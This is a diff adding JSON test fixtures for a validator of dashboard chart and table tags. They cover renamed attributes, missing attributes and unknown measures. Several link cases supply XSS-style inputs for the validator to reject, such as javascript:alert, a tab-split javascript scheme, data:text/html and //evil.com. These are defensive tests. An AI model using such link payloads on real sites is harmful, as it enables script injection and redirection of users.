+  },
+  {
+   "name": "format: <bar-chart measure=\"revenue\" by=\"region\" format=\"currency : usd, revenue:Currency:usd\"></bar-chart>",
+   "html": "<bar-chart measure=\"revenue\" by=\"region\" format=\"currency : usd, revenue:Currency:usd\"></bar-chart>",
+   "options": "dictionary",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "format: <data-table by=\"region\" measure=\"revenue\" format=\"revenue:1.5rem:bad < 1e3:good>=.5\"></data-table>",
+   "html": "<data-table by=\"region\" measure=\"revenue\" format=\"revenue:1.5rem:bad < 1e3:good>=.5\"></data-table>",
+   "options": "dictionary",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "link=https://shop.example.com/{region}?city={city}&amp;r={Revenue}",
+   "html": "<data-table by=\"region\" attributes=\"city\" measure=\"revenue\" link=\"https://shop.example.com/{region}?city={city}&amp;r={Revenue}\"></data-table>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "link=javascript:alert({region})",
+   "html": "<data-table by=\"region\" attributes=\"city\" measure=\"revenue\" link=\"javascript:alert({region})\"></data-table>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "link",
+     "message": "link=\"javascript:alert({region})\": a link is an http or https address, or one relative to the page. Write for instance link=\"https://shop.example.com/stores/{store}\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "link=JavaScript:x{region}",
+   "html": "<data-table by=\"region\" attributes=\"city\" measure=\"revenue\" link=\"JavaScript:x{region}\"></data-table>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "link",
+     "message": "link=\"JavaScript:x{region}\": a link is an http or https address, or one relative to the page. Write for instance link=\"https://shop.example.com/stores/{store}\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "link=data:text/html,{region}",
+   "html": "<data-table by=\"region\" attributes=\"city\" measure=\"revenue\" link=\"data:text/html,{region}\"></data-table>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "link",
+     "message": "link=\"data:text/html,{region}\": a link is an http or https address, or one relative to the page. Write for instance link=\"https://shop.example.com/stores/{store}\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "link=//evil.com/{region}",
+   "html": "<data-table by=\"region\" attributes=\"city\" measure=\"revenue\" link=\"//evil.com/{region}\"></data-table>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "link",
+     "message": "link=\"//evil.com/{region}\": a link is an http or https address, or one relative to the page. Write for instance link=\"https://shop.example.com/stores/{store}\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "link=ftp://x/{region}",
+   "html": "<data-table by=\"region\" attributes=\"city\" measure=\"revenue\" link=\"ftp://x/{region}\"></data-table>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "link",
+     "message": "link=\"ftp://x/{region}\": a link is an http or https address, or one relative to the page. Write for instance link=\"https://shop.example.com/stores/{store}\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "link=https://shop.example.com/{store}",
+   "html": "<data-table by=\"region\" attributes=\"city\" measure=\"revenue\" link=\"https://shop.example.com/{store}\"></data-table>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "link",
+     "message": "{store} in link is not a column of the table. The columns are: region, city, revenue."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "link=https://shop.example.com/",
+   "html": "<data-table by=\"region\" attributes=\"city\" measure=\"revenue\" link=\"https://shop.example.com/\"></data-table>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "link",
+     "message": "link=\"https://shop.example.com/\" names no column: write the column whose value goes in the address between braces, link=\"https://shop.example.com/stores/{store}\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "link= java\tscript:x{region}",
+   "html": "<data-table by=\"region\" attributes=\"city\" measure=\"revenue\" link=\" java\tscript:x{region}\"></data-table>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "link",
+     "message": "link=\" java\tscript:x{region}\": a link is an http or https address, or one relative to the page. Write for instance link=\"https://shop.example.com/stores/{store}\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "link=/regions/{ region }",
+   "html": "<data-table by=\"region\" attributes=\"city\" measure=\"revenue\" link=\"/regions/{ region }\"></data-table>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "link with an alias",
+   "html": "<data-table table=\"sales\" by=\"region\" measure=\"sum(revenue) as Revenue\" link=\"/regions/{region}/{revenue}\"></data-table>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "renamed attributes",
+   "html": "<bar-chart measures=\"revenue, orders\" by=\"region\" formats=\"revenue:eur\" lines=\"orders\" right-axis=\"orders\"></bar-chart>",
+   "errors": [
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "measures",
+     "message": "\"measures\" was renamed in 1.6.0: write measure=\"a, b\"."
+    },
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "formats",
+     "message": "\"formats\" was renamed in 1.6.0: write format=\"revenue:eur\"."
+    },
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "lines",
+     "message": "\"lines\" was renamed in 1.6.0: write format=\"measure:line\"."
+    },
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "right-axis",
+     "message": "\"right-axis\" was renamed in 1.6.0: write format=\"measure:right\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "renamed measures stands for measure",
+   "html": "<bar-chart measures=\"revenue\" by=\"region\"></bar-chart>",
+   "errors": [
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "measures",
+     "message": "\"measures\" was renamed in 1.6.0: write measure=\"a, b\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "renamed granularity",
+   "html": "<line-chart measure=\"revenue\" granularity=\"month\"></line-chart>",
+   "errors": [
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "line-chart",
+     "attribute": "granularity",
+     "message": "\"granularity\" was renamed in 1.6.0: write time=\"month\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "renamed sparkline-granularity and target-label",
+   "html": "<score-card measure=\"revenue\" sparkline-granularity=\"month\" target=\"1\" target-label=\"Budget\"></score-card>",
+   "errors": [
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "score-card",
+     "attribute": "sparkline-granularity",
+     "message": "\"sparkline-granularity\" was renamed in 1.6.0: write sparkline=\"month\"."
+    },
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "score-card",
+     "attribute": "target-label",
+     "message": "\"target-label\" was renamed in 1.6.0: write target=\"1200000:Budget\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "renamed tag <ui-filter>",
+   "html": "<ui-filter dimension=\"region\"></ui-filter>",
+   "errors": [
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "ui-filter",
+     "message": "<ui-filter> was renamed in 1.6.0: write <value-filter dimension=\"...\"> for a dimension, <option-filter option=\"...\"> for an option of the page."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "renamed tag <date-range-filter>",
+   "html": "<date-range-filter dimension=\"region\"></date-range-filter>",
+   "errors": [
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "date-range-filter",
+     "message": "<date-range-filter> was renamed in 1.6.0: write <period-filter>."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "renamed tag <simple-value>",
+   "html": "<simple-value dimension=\"region\"></simple-value>",
+   "errors": [
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "simple-value",
+     "message": "<simple-value> was renamed in 1.6.0: write <inline-value>."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "renamed tag <tables-list-chart>",
+   "html": "<tables-list-chart dimension=\"region\"></tables-list-chart>",
+   "errors": [
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "tables-list-chart",
+     "message": "<tables-list-chart> was renamed in 1.6.0: write <tables-list>."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "renamed tag <table-description-chart>",
+   "html": "<table-description-chart dimension=\"region\"></table-description-chart>",
+   "errors": [
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "table-description-chart",
+     "message": "<table-description-chart> was renamed in 1.6.0: write <table-columns>."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "renamed tag <table-chart>",
+   "html": "<table-chart dimension=\"region\"></table-chart>",
+   "errors": [
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "table-chart",
+     "message": "<table-chart> is a name of version 1, removed in 1.6.0: write <data-table>."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "renamed tag <date-range-picker>",
+   "html": "<date-range-picker dimension=\"region\"></date-range-picker>",
+   "errors": [
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "date-range-picker",
+     "message": "<date-range-picker> is a name of version 1, removed in 1.6.0: write <period-filter>."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "renamed tag <generic-chart>",
+   "html": "<generic-chart dimension=\"region\"></generic-chart>",
+   "errors": [
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "generic-chart",
+     "message": "<generic-chart> is a name of version 1, removed in 1.6.0: write <bar-chart>, <line-chart>, <pie-chart> or <doughnut-chart>."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "renamed tag <unytics-app>",
+   "html": "<unytics-app dimension=\"region\"></unytics-app>",
+   "errors": [
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "unytics-app",
+     "message": "<unytics-app> is a name of version 1, removed in 1.6.0: write <source-table name=\"...\" url=\"...\"> for each table."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "renamed options",
+   "html": "<value-filter dimension=\"region\" options=\"North, South\"></value-filter>",
+   "errors": [
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "value-filter",
+     "attribute": "options",
+     "message": "\"options\" was renamed in 1.6.0: write choices=\"...\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "renamed reference-line",
+   "html": "<line-chart measure=\"revenue\" reference-line=\"x\"></line-chart>",
+   "errors": [
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "line-chart",
+     "attribute": "reference-line",
+     "message": "\"reference-line\" was renamed in 1.6.0: write reference=\"100000:Target\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "renamed reference-label",
+   "html": "<line-chart measure=\"revenue\" reference-label=\"x\"></line-chart>",
+   "errors": [
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "line-chart",
+     "attribute": "reference-label",
+     "message": "\"reference-label\" was renamed in 1.6.0: write reference=\"100000:Target\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "renamed sparkline-by",
+   "html": "<line-chart measure=\"revenue\" sparkline-by=\"x\"></line-chart>",
+   "errors": [
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "line-chart",
+     "attribute": "sparkline-by",
+     "message": "\"sparkline-by\" was renamed in 1.6.0: write sparkline=\"month\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "renamed time-by",
+   "html": "<line-chart measure=\"revenue\" time-by=\"x\"></line-chart>",
+   "errors": [
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "line-chart",
+     "attribute": "time-by",
+     "message": "\"time-by\" was renamed in 1.6.0: write time=\"month\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "renamed time_by",
+   "html": "<line-chart measure=\"revenue\" time_by=\"x\"></line-chart>",
+   "errors": [
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "line-chart",
+     "attribute": "time_by",
+     "message": "\"time_by\" was renamed in 1.6.0: write time=\"month\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "version 1 attributes",
+   "html": "<table-chart by=\"region\" measure=\"revenue\"></table-chart>\n<score-card value=\"revenue\" order_by=\"revenue\" style_value=\"color: red\"></score-card>",
+   "errors": [
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "table-chart",
+     "message": "<table-chart> is a name of version 1, removed in 1.6.0: write <data-table>."
+    },
+    {
+     "code": "renamed",
+     "line": 2,
+     "tag": "score-card",
+     "attribute": "value",
+     "message": "\"value\" is a name of version 1, removed in 1.6.0: write measure=\"...\"."
+    },
+    {
+     "code": "renamed",
+     "line": 2,
+     "tag": "score-card",
+     "attribute": "order_by",
+     "message": "\"order_by\" is a name of version 1, removed in 1.6.0: write sort-by=\"revenue desc\"."
+    },
+    {
+     "code": "renamed",
+     "line": 2,
+     "tag": "score-card",
+     "attribute": "style_value",
+     "message": "\"style_value\" is a name of version 1, removed in 1.6.0. Remove it."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "version 1: breakdown_by",
+   "html": "<bar-chart table=\"orders\" measure=\"sum(revenue)\" by=\"country\" breakdown_by=\"x\"></bar-chart>",
+   "errors": [
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "breakdown_by",
+     "message": "\"breakdown_by\" is a name of version 1, removed in 1.6.0: write breakdown-by=\"...\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "version 1: breakdown_limit",
+   "html": "<bar-chart table=\"orders\" measure=\"sum(revenue)\" by=\"country\" breakdown_limit=\"x\"></bar-chart>",
+   "errors": [
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "breakdown_limit",
+     "message": "\"breakdown_limit\" is a name of version 1, removed in 1.6.0: write breakdown-limit=\"...\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "version 1: sort_by",
+   "html": "<bar-chart table=\"orders\" measure=\"sum(revenue)\" by=\"country\" sort_by=\"x\"></bar-chart>",
+   "errors": [
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "sort_by",
+     "message": "\"sort_by\" is a name of version 1, removed in 1.6.0: write sort-by=\"revenue desc\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "version 1: order-by",
+   "html": "<bar-chart table=\"orders\" measure=\"sum(revenue)\" by=\"country\" order-by=\"x\"></bar-chart>",
+   "errors": [
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "order-by",
+     "message": "\"order-by\" is a name of version 1, removed in 1.6.0: write sort-by=\"revenue desc\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "version 1: sort-asc",
+   "html": "<bar-chart table=\"orders\" measure=\"sum(revenue)\" by=\"country\" sort-asc=\"x\"></bar-chart>",
+   "errors": [
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "sort-asc",
+     "message": "\"sort-asc\" is a name of version 1, removed in 1.6.0: write sort-by=\"revenue asc\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "version 1: sort_asc",
+   "html": "<bar-chart table=\"orders\" measure=\"sum(revenue)\" by=\"country\" sort_asc=\"x\"></bar-chart>",
+   "errors": [
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "sort_asc",
+     "message": "\"sort_asc\" is a name of version 1, removed in 1.6.0: write sort-by=\"revenue asc\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "version 1: date_column",
+   "html": "<bar-chart table=\"orders\" measure=\"sum(revenue)\" by=\"country\" date_column=\"x\"></bar-chart>",
+   "errors": [
+    {
+     "code": "renamed",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "date_column",
+     "message": "\"date_column\" is a name of version 1, removed in 1.6.0: write date-column=\"...\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "value is an attribute of value-filter",
+   "html": "<value-filter dimension=\"channel\" type=\"toggle\" value=\"Web\"></value-filter>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "missing-attribute: measure",
+   "html": "<bar-chart by=\"region\"></bar-chart>",
+   "errors": [
+    {
+     "code": "missing-attribute",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "measure",
+     "message": "<bar-chart> needs a \"measure\" attribute. As in <bar-chart measure=\"revenue, margin_rate\" by=\"region\" format=\"revenue:eur, margin_rate:pct:line:right\" sort-by=\"revenue desc\" limit=\"10\"></bar-chart>"
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "missing-attribute: score-card",
+   "html": "<score-card></score-card>",
+   "errors": [
+    {
+     "code": "missing-attribute",
+     "line": 1,
+     "tag": "score-card",
+     "attribute": "measure",
+     "message": "<score-card> needs a \"measure\" attribute. As in <score-card measure=\"revenue\" compare=\"year\" compare-label=\"vs last year\" sparkline=\"month\" target=\"1200000:Budget\"></score-card>"
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "missing-attribute: dimension",
+   "html": "<value-filter type=\"select\"></value-filter>",
+   "errors": [
+    {
+     "code": "missing-attribute",
+     "line": 1,
+     "tag": "value-filter",
+     "attribute": "dimension",
+     "message": "<value-filter> needs a \"dimension\" attribute. As in <value-filter dimension=\"region\" type=\"select\" label=\"Region\"></value-filter>"
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "missing-attribute: option",
+   "html": "<option-filter type=\"toggle\"></option-filter>",
+   "errors": [
+    {
+     "code": "missing-attribute",
+     "line": 1,
+     "tag": "option-filter",
+     "attribute": "option",
+     "message": "<option-filter> needs a \"option\" attribute. As in <option-filter option=\"date_granularity\" type=\"segmented\" choices=\"week:Week, month:Month\"></option-filter>"
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "an option filter and a table by",
+   "html": "<option-filter option=\"date_granularity\" choices=\"week, month\"></option-filter><data-table by=\"region\"></data-table>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "measure-option stands for measure",
+   "html": "<line-chart measure-option=\"metric\" time=\"month\"></line-chart><data-table by-option=\"axis\"></data-table><score-card measure-option=\"metric\"></score-card>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "another manifest",
+   "html": "<my-chart></my-chart><my-chart metric-option=\"kpi\"></my-chart>",
+   "options": {
+    "manifest": {
+     "tags": {
+      "my-chart": {
+       "kind": "chart",
+       "attributes": {
+        "metric": {
+         "type": "measure"
+        },
+        "metric-option": {
+         "type": "text"
+        }
+       },
+       "requires": [
+        [
+         "metric",
+         "metric-option"
+        ]
+       ]
+      }
+     }
+    }
+   },
+   "errors": [
+    {
+     "code": "missing-attribute",
+     "line": 1,
+     "tag": "my-chart",
+     "attribute": "metric",
+     "message": "<my-chart> needs a \"metric\" attribute."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "several-measures on a score-card",
+   "html": "<score-card measure=\"revenue, orders\"></score-card>",
+   "errors": [
+    {
+     "code": "several-measures",
+     "line": 1,
+     "tag": "score-card",
+     "attribute": "measure",
+     "message": "measure=\"revenue, orders\" has 2 measures. <score-card> shows one measure. Write one <score-card> per measure, or a <data-table measure=\"...\"> for several."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "several measures on a bar chart",
+   "html": "<bar-chart measure=\"revenue, orders\" by=\"region\"></bar-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "several-measures on a pie",
+   "html": "<pie-chart measure=\"revenue, orders\" by=\"region\"></pie-chart>",
+   "errors": [
+    {
+     "code": "several-measures",
+     "line": 1,
+     "tag": "pie-chart",
+     "attribute": "measure",
+     "message": "measure=\"revenue, orders\" has 2 measures. <pie-chart> shows one measure. Write one <pie-chart> per measure, or a <data-table measure=\"...\"> for several."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "a comma inside a call",
+   "html": "<score-card table=\"sales\" measure=\"round(sum(revenue), 2)\"></score-card>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "a table without by",
+   "html": "<data-table measure=\"revenue, orders\"></data-table>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "repeat-by and breakdown-by",
+   "html": "<line-chart measure=\"revenue\" time=\"month\" breakdown-by=\"channel\" repeat-by=\"region\"></line-chart>",
+   "errors": [
+    {
+     "code": "conflicting-attributes",
+     "line": 1,
+     "tag": "line-chart",
+     "attribute": "repeat-by",
+     "message": "breakdown-by and repeat-by cannot be used together on <line-chart>: a chart takes one second dimension. Keep one of the two."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "repeat-by with two measures",
+   "html": "<bar-chart measure=\"revenue, orders\" by=\"channel\" repeat-by=\"region\"></bar-chart>",
+   "errors": [
+    {
+     "code": "conflicting-attributes",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "repeat-by",
+     "message": "repeat-by takes one measure: write one <bar-chart> per measure, or measure=\"revenue\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "repeat-by, right",
+   "html": "<bar-chart table=\"orders\" measure=\"sum(revenue) as Revenue\" by=\"channel\" repeat-by=\"country\" horizontal></bar-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "wrong-mode: breakdown-limit",
+   "html": "<bar-chart measure=\"revenue\" by=\"region\" breakdown-by=\"channel\" breakdown-limit=\"3\"></bar-chart>",
+   "errors": [
+    {
+     "code": "wrong-mode",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "breakdown-limit",
+     "message": "\"breakdown-limit\" only works with table=\"...\", where measure and by are SQL expressions. Remove it, or add table."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "wrong-mode: compare with table",
+   "html": "<line-chart table=\"sales\" measure=\"sum(revenue)\" by=\"date\" compare=\"year\"></line-chart>",
+   "errors": [
+    {
+     "code": "wrong-mode",
+     "line": 1,
+     "tag": "line-chart",
+     "attribute": "compare",
+     "message": "\"compare\" only works without table, with the measures the server knows. Remove it, or remove table."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "where and date-column with table",
+   "html": "<bar-chart table=\"sales\" measure=\"sum(revenue)\" by=\"region\" where=\"revenue > 0\" date-column=\"date\"></bar-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "unknown-measure",
+   "html": "<bar-chart measure=\"profit\" by=\"region\"></bar-chart>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "unknown-measure",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "measure",
+     "message": "\"profit\" is not a measure the server knows. The measures are: revenue, orders."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "unknown-dimension",
+   "html": "<bar-chart measure=\"revenue\" by=\"regions\"></bar-chart>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "unknown-dimension",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "by",
+     "message": "\"regions\" is not a dimension the server knows. Did you mean \"region\"? The dimensions are: region, channel."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "unknown names of a table",
+   "html": "<data-table by=\"region, country\" attributes=\"city, manager\" measure=\"revenue, margin\" sort-by=\"margin desc\"></data-table>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "unknown-dimension",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "by",
+     "message": "\"country\" is not a dimension the server knows. The dimensions are: region, channel."
+    },
+    {
+     "code": "unknown-dimension",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "attributes",
+     "message": "\"manager\" is not a attribute the server knows. The attributes are: city."
+    },
+    {
+     "code": "unknown-measure",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "measure",
+     "message": "\"margin\" is not a measure the server knows. The measures are: revenue, orders."
+    },
+    {
+     "code": "unknown-measure",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "sort-by",
+     "message": "\"margin\" is not a measure or dimension the server knows. The measure or dimensions are: revenue, orders, region, channel, city."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "unknown breakdown and filter",
+   "html": "<bar-chart measure=\"revenue\" by=\"region\" breakdown-by=\"store\"></bar-chart><value-filter dimension=\"brand\"></value-filter>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "unknown-dimension",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "breakdown-by",
+     "message": "\"store\" is not a dimension the server knows. The dimensions are: region, channel."
+    },
+    {
+     "code": "unknown-dimension",
+     "line": 1,
+     "tag": "value-filter",
+     "attribute": "dimension",
+     "message": "\"brand\" is not a dimension the server knows. The dimensions are: region, channel."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "no dictionary",
+   "html": "<bar-chart measure=\"profit\" by=\"store\"></bar-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "a dictionary and table",
+   "html": "<bar-chart table=\"sales\" measure=\"sum(profit)\" by=\"store\"></bar-chart>",
+   "options": "dictionary",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "a dictionary of measures only",
+   "html": "<bar-chart measure=\"profit\" by=\"store\"></bar-chart>",
+   "options": {
+    "dictionary": {
+     "metrics": [
+      "profit"
+     ]
+    }
+   },
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "30 names are not listed",
+   "html": "<score-card measure=\"profit\"></score-card>",
+   "options": "many",
+   "errors": [
+    {
+     "code": "unknown-measure",
+     "line": 1,
+     "tag": "score-card",
+     "attribute": "measure",
+     "message": "\"profit\" is not a measure the server knows."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "a dictionary of objects",
+   "html": "<score-card measure=\"profit\"></score-card>",
+   "options": {
+    "dictionary": {
+     "metrics": [
+      {
+       "name": "revenue"
+      },
+      "orders",
+      null,
+      {
+       "label": "x"
+      }
+     ]
+    }
+   },
+   "errors": [
+    {
+     "code": "unknown-measure",
+     "line": 1,
+     "tag": "score-card",
+     "attribute": "measure",
+     "message": "\"profit\" is not a measure the server knows. The measures are: revenue, orders."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "sort-by a time series",
+   "html": "<line-chart measure=\"revenue\" time=\"month\" sort-by=\"date\"></line-chart><bar-chart measure=\"revenue\" by=\"region\" sort-by=\"nothing asc\"></bar-chart>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "unknown-measure",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "sort-by",
+     "message": "\"nothing\" is not a measure or dimension the server knows. The measure or dimensions are: revenue, orders, region, channel, city."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "color and size of a scatter",
+   "html": "<scatter-chart measure=\"revenue, orders\" by=\"region\" color=\"town\" size=\"profit\"></scatter-chart>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "unknown-dimension",
+     "line": 1,
+     "tag": "scatter-chart",
+     "attribute": "color",
+     "message": "\"town\" is not a attribute the server knows. The attributes are: city."
+    },
+    {
+     "code": "unknown-measure",
+     "line": 1,
+     "tag": "scatter-chart",
+     "attribute": "size",
+     "message": "\"profit\" is not a measure the server knows. The measures are: revenue, orders."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "synonyms: <score-card measure=\"turnover\"></score-card>",
+   "html": "<score-card measure=\"turnover\"></score-card>",
+   "options": "synonyms",
+   "errors": [
+    {
+     "code": "unknown-measure",
+     "line": 1,
+     "tag": "score-card",
+     "attribute": "measure",
+     "message": "\"turnover\" is not a measure the server knows. Did you mean \"revenue\"? The measures are: revenue, orders."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "synonyms: <bar-chart measure=\"revenue\" by=\"area\"></bar-chart>",
+   "html": "<bar-chart measure=\"revenue\" by=\"area\"></bar-chart>",
+   "options": "synonyms",
+   "errors": [
+    {
+     "code": "unknown-dimension",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "by",
+     "message": "\"area\" is not a dimension the server knows. Did you mean \"region\"? The dimensions are: region, channel."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "synonyms: <data-table by=\"region\" attributes=\"town\" measure=\"revenue\"></data-table>",
+   "html": "<data-table by=\"region\" attributes=\"town\" measure=\"revenue\"></data-table>",
+   "options": "synonyms",
+   "errors": [
+    {
+     "code": "unknown-dimension",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "attributes",
+     "message": "\"town\" is not a attribute the server knows. Did you mean \"city\"? The attributes are: city."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "synonyms: <data-table by=\"region\" measure=\"revenue\" sort-by=\"sales\"></data-table>",
+   "html": "<data-table by=\"region\" measure=\"revenue\" sort-by=\"sales\"></data-table>",
+   "options": "synonyms",
+   "errors": [
+    {
+     "code": "unknown-measure",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "sort-by",
+     "message": "\"sales\" is not a measure or dimension the server knows. Did you mean \"revenue\"? The measure or dimensions are: revenue, orders, region, channel, city."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "synonyms: <bar-chart measure=\"area\"></bar-chart>",
+   "html": "<bar-chart measure=\"area\"></bar-chart>",
+   "options": "synonyms",
+   "errors": [
+    {
+     "code": "unknown-measure",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "measure",
+     "message": "\"area\" is not a measure the server knows. The measures are: revenue, orders."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "synonyms: <bar-chart measure=\"size\"></bar-chart>",
